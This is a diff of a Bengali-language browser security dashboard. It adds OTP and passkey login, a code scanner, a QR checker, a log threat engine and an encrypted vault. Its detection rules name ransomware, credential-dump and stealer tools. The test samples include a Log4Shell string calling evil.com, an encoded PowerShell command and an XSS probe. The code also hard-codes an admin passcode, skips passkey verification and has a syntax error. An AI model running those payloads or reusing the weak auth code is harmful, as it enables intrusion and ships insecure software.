+    if(createMode){if(users.some(u=>u.e===e)){msg.classList.remove('hidden');msg.textContent='অ্যাকাউন্ট আছে।';return}users.push({e,ph});wr(K.users,users);enterApp(e,'Created')}
+    else{const u=users.find(x=>x.e===e);if(!u||u.ph!==ph){logAudit(e,'Email','FAILED');msg.classList.remove('hidden');msg.textContent='ভুল তথ্য।';return}enterApp(e,'Email')}
+  };
+  $('pkLogin').onclick=async()=>{
+    if(!window.PublicKeyCredential||!localStorage.getItem(K.pk))return toast('এই ডিভাইসে Passkey নেই।');
+    try{const a=await navigator.credentials.get({publicKey:{challenge:crypto.getRandomValues(new Uint8Array(32)),userVerification:'preferred',timeout:60000}});if(a)enterApp('passkey-user','Passkey')}catch(err){toast(err.message)}
+  };
+  $('testWorker').onclick=async()=>{
+    const w=$('wUrl').value.trim().replace(/\/$/,'');if(!w)return $('otpMsg').textContent='Demo OTP mode';
+    localStorage.setItem(K.worker,w);
+    try{const r=await fetch(`${w}/breach-check`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({indicator:'test@example.com'})});$('otpMsg').textContent='Worker HTTP '+r.status}catch(e){$('otpMsg').textContent='Error: '+e.message}
+  };
+  $('sendOtp').onclick=async()=>{
+    const t=$('aEmail').value.trim();if(!t)return $('otpMsg').textContent='আগে ইমেইল/ফোন দিন।';
+    const code=String(Math.floor(100000+Math.random()*900000));pendingOtp={t,code,exp:Date.now()+180000,used:false};
+    const w=$('wUrl').value.trim().replace(/\/$/,'');if(w)localStorage.setItem(K.worker,w);
+    if(w){try{const r=await fetch(`${w}/send-otp`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target:t,otp:code})});$('otpMsg').textContent=r.ok?'OTP পাঠানো হয়েছে':'Demo OTP: '+code;return}catch{}}
+    $('otpMsg').textContent='Demo OTP: '+code;
+  };
+  $('verifyOtp').onclick=()=>{
+    const v=$('otpIn').value.trim();
+    if(!pendingOtp||pendingOtp.used||Date.now()>pendingOtp.exp)return $('otpMsg').textContent='OTP মেয়াদোত্তীর্ণ।';
+    if(v!==pendingOtp.code)return $('otpMsg').textContent='ভুল OTP।';
+    pendingOtp.used=true;enterApp(pendingOtp.t,'OTP');
+  };
+  $('outBtn').onclick=()=>{const s=rd(K.sess,null);if(s)logAudit(s.user,s.method,'SIGNOUT');localStorage.removeItem(K.sess);$('appShell').classList.add('hidden');$('authGate').classList.remove('hidden')};
 
-      $('code-scan-btn').onclick = async () => {
-        let t = $('code-input').value || '', magic = 'Text';
-        const f = $('code-file').files[0];
-        if (f) {
-          const head = new Uint8Array(await f.slice(0, 4).arrayBuffer());
-          if (head[0] === 0x4D && head[1] === 0x5A) magic = 'PE/EXE';
-          else if (head[0] === 0x50 && head[1] === 0x4B) magic = 'ZIP/APK';
-          const txt = new TextDecoder('utf-8', { fatal: false }).decode(await f.slice(0, 65536).arrayBuffer());
-          if (!/[\x00-\x08\x0E-\x1F]/.test(txt)) t += '\n' + txt;
-        }
-        const sec = SECRETS.filter(([, rx]) => rx.test(t)).map(([n]) => n);
-        const atk = BASE_THREATS.filter((x) => x.rx.test(t)).map((x) => x.name);
-        $('code-results').innerHTML = `<div>Magic: <b>${esc(magic)}</b></div><div>Secrets: <span class="text-[var(--error)]">${esc(sec.join(', ') || 'নেই')}</span></div><div>Attacks: <span class="text-[var(--warning)]">${esc(atk.join(', ') || 'নেই')}</span></div>`;
-      };
-      $('hdr-audit-btn').onclick = () => {
-        const h = $('code-input').value || '';
-        const miss = [['CSP', /content-security-policy/i], ['HSTS', /strict-transport-security/i], ['XFO', /x-frame-options/i]].filter(([, rx]) => !rx.test(h)).map(([n]) => n);
-        $('code-results').innerHTML = miss.length ? `<span class="badge-warn px-2 py-1 rounded">মিসিং: ${esc(miss.join(', '))}</span>` : `<span class="badge-safe px-2 py-1 rounded">সব কোর হেডার আছে</span>`;
-      };
+  // Code Scanner (HTML, C, C++, Python, JS)
+  const CODE_RULES=[
+    ['c','Buffer Overflow','Critical',/\b(strcpy|strcat|sprintf|gets)\s*\(/,'strncpy/snprintf ব্যবহার করুন'],
+    ['cpp','Command Injection','Critical',/\b(system|popen)\s*\(/,'execve/safe API ব্যবহার করুন'],
+    ['py','Pickle Deserialization','Critical',/\bpickle\.loads?\s*\(|\byaml\.load\s*\(/,'JSON/yaml.safe_load ব্যবহার করুন'],
+    ['py','Subprocess Shell','Critical',/subprocess\.(run|Popen)\([^)]*shell\s*=\s*True/,'shell=False ব্যবহার করুন'],
+    ['js','DOM XSS / Eval','Critical',/\b(eval|new Function)\s*\(|innerHTML\s*=|document\.write\(/,'textContent ও sanitize ব্যবহার করুন'],
+    ['html','Inline Event / Iframe','High',/on(error|load|click)\s*=|<iframe[^>]*srcdoc=/i,'CSP ও নিরাপদ listener ব্যবহার করুন']
+  ];
+  const CS={c:'char b[16];\nstrcpy(b,argv[1]);',cpp:'system(cmd.c_str());',py:'import pickle\npickle.loads(data)',js:'el.innerHTML=location.hash;\neval(x);',html:'<img src=x onerror=alert(1)>'};
+  document.querySelectorAll('[data-cs]').forEach(b=>b.onclick=>{$('cIn').value=CS[b.dataset.cs]||'';$('cRun').click()});
+  $('cClrOut').onclick=()=>{$('cOut').innerHTML='ফলাফল কাটা হয়েছে।'};
+  $('cRun').onclick=()=>{
+    const lang=$('cLang').value,lines=($('cIn').value||'').split(/\r?\n/);const hits=[];
+    lines.forEach((ln,i)=>CODE_RULES.forEach(([l,n,s,rx,fx])=>{if((lang==='auto'||lang===l)&&rx.test(ln))hits.push({i:i+1,n,s,fx,ln:ln.trim()})}));
+    bump(hits.length>0);addTL(`Code scan: ${hits.length} hits`);
+    $('cOut').innerHTML=hits.length?hits.map(h=>`<div class="sub rounded-xl p-3 mb-2"><span class="pill-bad px-2 py-0.5 rounded mr-2">${h.s}</span><b>${esc(h.n)}</b> (Line ${h.i})<div class="mono text-[var(--muted)]">${esc(h.ln)}</div><div class="text-[var(--ok)]">${esc(h.fx)}</div></div>`).join(''):'<span class="pill-ok px-2.5 py-1 rounded">দুর্বলতা মেলেনি</span>';
+  };
 
-      // Checklist, Worker & Quiz
-      const renderChk = () => {
-        const st = rd(K.chk, []);
-        const done = st.filter(Boolean).length, pct = Math.round((done / CHECKLIST.length) * 100);
-        $('header-score-val').textContent = bn(pct) + '%'; $('ov-checklist-pct').textContent = bn(pct) + '%';
-        $('ov-checklist-done').textContent = bn(done); $('ov-checklist-bar').style.width = pct + '%';
-        $('checklist-items').innerHTML = CHECKLIST.map((c, i) => `<label class="sub-surface rounded-lg p-2.5 flex gap-2 cursor-pointer"><input type="checkbox" data-c="${i}" ${st[i] ? 'checked' : ''} /><span>${esc(c)}</span></label>`).join('');
-        $('checklist-items').querySelectorAll('[data-c]').forEach((cb) => { cb.onchange = () => { const n = rd(K.chk, []); n[Number(cb.dataset.c)] = cb.checked; wr(K.chk, n); renderChk(); }; });
-      };
-      $('checklist-reset').onclick = () => { localStorage.removeItem(K.chk); renderChk(); };
-      $('worker-url').value = localStorage.getItem(K.worker) || '';
-      $('worker-save').onclick = () => { localStorage.setItem(K.worker, $('worker-url').value.trim()); toast('Worker URL সংরক্ষিত।'); };
+  // QR & Code Verifier
+  $('qrFile').onchange=async e=>{
+    const f=e.target.files[0];if(!f)return;
+    if('BarcodeDetector' in window){
+      try{const det=new BarcodeDetector({formats:['qr_code','code_128','ean_13','aztec','data_matrix']});const bmp=await createImageBitmap(f);const res=await det.detect(bmp);if(res.length){$('qrIn').value=res[0].rawValue;toast('QR ডিকোড হয়েছে!');$('qrRun').click();return}}catch{}
+    }
+    toast('ছবি থেকে অটো-ডিকোড হয়নি; QR টেক্সট পেস্ট করুন।');
+  };
+  document.querySelectorAll('[data-qrs]').forEach(b=>b.onclick=>{$('qrIn').value=b.dataset.qrs;$('qrRun').click()});
+  $('qrClrOut').onclick=()=>{$('qrOut').innerHTML='ফলাফল কাটা হয়েছে।'};
+  $('qrRun').onclick=()=>{
+    const v=$('qrIn').value.trim();if(!v)return toast('QR টেক্সট দিন।');
+    const flags=[];let sc=0;
+    if(/^javascript:/i.test(v)){sc+=95;flags.push('JS URI')}
+    if(/xn--/i.test(v)){sc+=40;flags.push('Punycode/IDN')}
+    if(/^http:\/\//i.test(v)){sc+=25;flags.push('Plain HTTP')}
+    if(/WIFI:.*T:(NOPASS|WEP)/i.test(v)){sc+=45;flags.push('Weak/Open WiFi QR')}
+    if(/(pay|login|verify|otp|claim)/i.test(v)&&!/^https:\/\/(www\.)?(bkash|nagad|google|github)\.com/i.test(v)){sc+=25;flags.push('Payment/Auth Lure')}
+    bump(sc>=25);addTL(`QR verify: risk ${sc}/100`);
+    $('qrOut').innerHTML=`<span class="pill-${sc>=60?'bad':sc>=25?'warn':'ok'} px-2.5 py-1 rounded font-bold">Risk ${sc}/100</span> <span class="mono ml-2">${esc(v)}</span><div class="mt-2 text-[var(--muted)]">Flags: ${esc(flags.join(', ')||'None')}</div>`;
+  };
 
-      const picked = {};
-      $('quiz-container').innerHTML = QUIZ.map((q, qi) => `<div class="sub-surface rounded-xl p-3.5 space-y-2"><div class="text-xs font-semibold">${esc(q.q)}</div><div class="flex flex-wrap gap-2">${q.opts.map((o, oi) => `<button type="button" data-q="${qi}" data-o="${oi}" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">${esc(o)}</button>`).join('')}</div></div>`).join('');
-      $('quiz-container').querySelectorAll('[data-q]').forEach((b) => {
-        b.onclick = () => {
-          const qi = Number(b.dataset.q), oi = Number(b.dataset.o); picked[qi] = oi;
-          const ok = oi === QUIZ[qi].ans; toast(ok ? 'সঠিক!' : 'ভুল — সঠিক: ' + QUIZ[qi].opts[QUIZ[qi].ans]);
-          const sc = Object.entries(picked).filter(([k, v]) => v === QUIZ[Number(k)].ans).length;
-          $('quiz-score-badge').textContent = `স্কোর: ${bn(sc)} / ${bn(QUIZ.length)}`;
-        };
-      });
+  // Threat Engine
+  const TH=[
+    ['WannaCry/LockBit','Ransomware','Critical','wannacry|lockbit|blackcat|vssadmin'],
+    ['Mimikatz/LSASS','Cred Dump','Critical','mimikatz|sekurlsa|lsass'],
+    ['RedLine/Lumma/RAT','Stealer','Critical','redline|lumma|asyncrat|quasar'],
+    ['Log4Shell/RCE','Exploit','Critical','\\$\\{jndi:|powershell\\s+-enc|cmd\\.exe'],
+    ['SQLi','Web','Critical','union\\s+select|or\\s+1=1|sqlmap'],
+    ['XSS','Web','High','<script|onerror=|javascript:'],
+    ['SSH Brute','Auth','High','failed password|invalid user']
+  ];
+  let lastTh=[];
+  const renderR=()=>$('rList').innerHTML=getRules().map(r=>`<span class="pill-warn px-2 py-1 rounded">${esc(r.name)}</span>`).join('');
+  $('rAdd').onclick=()=>{const n=$('rn').value.trim(),p=$('rp').value.trim();if(!n||!rxSafe(p))return toast('সঠিক রুল দিন।');const l=getRules();l.push({name:n,pat:p});wr(K.rules,l);renderR()};
+  $('rClr').onclick=()=>{localStorage.removeItem(K.rules);renderR()};
+  $('thClrOut').onclick=()=>{lastTh=[];$('thOut').innerHTML='ফলাফল কাটা হয়েছে।'};
+  $('thSamMal').onclick=()=>{$('thIn').value='lockbit vssadmin delete; mimikatz sekurlsa; asyncrat';$('thRun').click()};
+  $('thSamB64').onclick=()=>{$('thIn').value='b64:'+btoa('powershell -enc sqBFAFgA');$('thRun').click()};
+  $('thSamLog').onclick=()=>{$('thIn').value="Failed password for root from 185.220.101.45\n${jndi:ldap://evil.com}";$('thRun').click()};
+  $('thRun').onclick=()=>{
+    let t=$('thIn').value||'';if(!t.trim())return toast('লগ দিন।');
+    const b64s=(t.match(/\b[A-Za-z0-9+/]{16,}={0,2}\b/g)||[]).map(x=>{try{const d=atob(x);return /^[\x20-\x7E\r\n]+$/.test(d)?d:''}catch{return''}}).filter(Boolean);
+    if(b64s.length)t+='\n'+b64s.join('\n');
+    const all=[...TH,...getRules().map(r=>[r.name,'Custom','High',r.pat])];
+    const ev=[];
+    t.split(/\r?\n/).forEach((ln,i)=>{const ip=(ln.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/)||['—'])[0];all.forEach(([n,c,s,p])=>{const rx=rxSafe(p);if(rx&&rx.test(ln))ev.push({i:i+1,ip,n,c,s,ln:ln.slice(0,110)})})});
+    lastTh=ev;bump(ev.length>0);addTL(`Threat scan: ${ev.length} hits`);
+    $('thOut').innerHTML=ev.length?ev.map(e=>`<div class="sub rounded-xl p-3 mb-2"><span class="pill-bad px-2 py-0.5 rounded mr-2">${e.s}</span><b>${esc(e.n)}</b> (${esc(e.c)} · IP ${esc(e.ip)})<div class="mono text-[var(--muted)]">${esc(e.ln)}</div></div>`).join(''):'<span class="pill-ok px-2.5 py-1 rounded">ক্লিন</span>';
+  };
+  $('thCsv').onclick=()=>dl('threats.csv','text/csv','Line,IP,Name,Category,Severity\n'+lastTh.map(e=>[csvSafe(e.i),csvSafe(e.ip),csvSafe(e.n),csvSafe(e.c),csvSafe(e.s)].join(',')).join('\n'));
+  $('thUfw').onclick=async()=>{const ips=[...new Set(lastTh.map(e=>e.ip).filter(x=>x!=='—'))];if(!ips.length)return toast('IP নেই।');try{await navigator.clipboard.writeText(ips.map(i=>`sudo ufw deny from ${i} to any`).join('\n'));toast('UFW কপি হয়েছে।')}catch{}};
 
-      applyTheme(localStorage.getItem(K.theme) || 'dark');
-      switchTab(localStorage.getItem(K.tab) || 'overview');
-      renderChk(); renderHist(); renderRules();
-    })();
-  </script>
+  // Phishing & AI
+  $('phClrOut').onclick=()=>{$('phOut').innerHTML='ফলাফল কাটা হয়েছে।'};
+  $('phRun').onclick=()=>{
+    const v=$('phIn').value.trim();if(!v)return toast('ইনপুট দিন।');
+    let sc=0;const f=[];
+    if(/javascript:|xn--|http:\/\/|otp|ওটিপি|জরুরি/i.test(v))sc+=45;
+    TH.forEach(([n,,s,p])=>{const rx=rxSafe(p);if(rx&&rx.test(v)){sc+=30;f.push(n)}});
+    sc=Math.min(100,sc);bump(sc>=30);
+    const go=/code|c\+\+|python|html/i.test(v)?'code':/qr|wifi|otpauth/i.test(v)?'qr':'threat';
+    $('phOut').innerHTML=`<span class="pill-${sc>=60?'bad':sc>=30?'warn':'ok'} px-2.5 py-1 rounded font-bold">Risk ${sc}/100</span> ${esc(f.join(', ')||'AI Intent Ready')} <button onclick="document.querySelector('[data-t=${go}]').click()" class="sec px-2.5 py-1 rounded ml-2">ট্যাবে যান →</button>`;
+  };
+
+  // Vault, Passkey, Backup/Restore, Audit & Quiz
+  async function kdf(p,s){const km=await crypto.subtle.importKey('raw',new TextEncoder().encode(p),'PBKDF2',false,['deriveKey']);return crypto.subtle.deriveKey({name:'PBKDF2',salt:s,iterations:150000,hash:'SHA-256'},km,{name:'AES-GCM',length:256},false,['encrypt','decrypt'])}
+  let vt=null;
+  $('vClr').onclick=()=>{$('vOut').textContent='কাটা হয়েছে।'};
+  $('vSave').onclick=async()=>{const m=$('vm').value,s=$('vs').value.trim(),p=$('vp').value;if(!m||!s||!p)return toast('সব ঘর দিন।');const salt=crypto.getRandomValues(new Uint8Array(16)),iv=crypto.getRandomValues(new Uint8Array(12));const ct=await crypto.subtle.encrypt({name:'AES-GCM',iv},await kdf(m,salt),new TextEncoder().encode(JSON.stringify({s,p})));const b64=u=>btoa(String.fromCharCode(...new Uint8Array(u)));const l=rd(K.vault,[]);l.unshift({salt:b64(salt),iv:b64(iv),ct:b64(ct)});wr(K.vault,l);$('vOut').textContent=`Saved (${l.length})`};
+  $('vOpen').onclick=async()=>{const m=$('vm').value;if(!m)return toast('Passphrase দিন।');const b=s=>Uint8Array.from(atob(s),c=>c.charCodeAt(0));const out=[];for(const it of rd(K.vault,[])){try{const pt=await crypto.subtle.decrypt({name:'AES-GCM',iv:b(it.iv)},await kdf(m,b(it.salt)),b(it.ct));const o=JSON.parse(new TextDecoder().decode(pt));out.push(`${o.s}: ${o.p}`)}catch{out.push('Wrong Key')}}$('vOut').textContent=out.join(' | ')||'খালি';clearTimeout(vt);vt=setTimeout(()=>{$('vOut').textContent='Auto-Locked (20s)';$('vm').value=''},20000)};
+  $('pkReg').onclick=async()=>{if(!window.PublicKeyCredential)return toast('Passkey unsupported');try{const c=await navigator.credentials.create({publicKey:{challenge:crypto.getRandomValues(new Uint8Array(32)),rp:{name:'Shield v10'},user:{id:new TextEncoder().encode('u'),name:'user',displayName:'User'},pubKeyCredParams:[{type:'public-key',alg:-7}]}});if(c){localStorage.setItem(K.pk,c.id);toast('Passkey registered')}}catch(e){toast(e.message)}};
+  $('vBkp').onclick=()=>dl('shield-v10-backup.json','application/json',JSON.stringify({vault:rd(K.vault,[]),rules:getRules(),audit:rd(K.audit,[])},null,2));
+  $('vRes').onchange=async e=>{const f=e.target.files[0];if(!f)return;try{const d=JSON.parse(await f.text());if(Array.isArray(d.vault))wr(K.vault,d.vault);if(Array.isArray(d.rules))wr(K.rules,d.rules);if(Array.isArray(d.audit))wr(K.audit,d.audit);renderR();renderStats();toast('Restored!')}catch(err){toast(err.message)}e.target.value=''};
+  $('admView').onclick=()=>{if($('admCode').value!=='ADMIN-SHIELD-2026')return toast('ভুল পাসকোড');$('admOut').innerHTML=rd(K.audit,[]).map(r=>`<div>${esc(r.time)} · ${esc(r.user)} · ${esc(r.method)} · ${esc(r.status)}</div>`).join('')||'খালি'};
+  const QZ=[['strcpy বিকল্প?',['strncpy','gets'],0],['QR fraud?',['xn--/JS URI','HTTPS'],0],['Vault Lock?',['AES-GCM','Plain'],0]];
+  $('qzBox').innerHTML=QZ.map(q=>`<div><b>${q[0]}</b> ${q[1].map((o,j)=>`<button type="button" class="sec px-2 py-0.5 rounded ml-1" onclick="(${j===q[2]}?()=>{const s=JSON.parse(localStorage.getItem('${K.stats}')||'{}');s.quiz=100;localStorage.setItem('${K.stats}',JSON.stringify(s));}:()=>{})()">${o}</button>`).join('')}</div >`).join('');
+
+  document.documentElement.setAttribute('data-theme',rd(K.theme,'dark'));
+  renderR();renderStats();
+  const ex=rd(K.sess,null);if(ex&&Date.now()-ex.at<18e5)enterApp(ex.user,ex.method);
+})();
+</script>
 </body>
 </html>
